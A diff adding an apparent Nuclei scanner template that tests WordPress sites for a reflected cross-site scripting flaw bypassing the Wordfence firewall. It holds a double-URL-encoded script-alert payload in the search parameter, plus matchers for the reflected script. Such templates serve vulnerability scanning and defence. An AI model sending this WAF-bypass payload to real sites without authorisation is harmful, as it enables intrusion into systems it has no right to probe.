@@ -1,0 +1,32 @@
+id: wordpress-wordfence-waf-bypass-xss
+info:
+  name: Wordpress Wordfence - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wordpress
+  - wordfence
+  - xss
+  - bypass
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?s=ax6zt%2522%253e%253cscript%253ealert%2528document.domain%2529%253c%252fscript%253ey6uu6'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <script>alert(document.domain)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
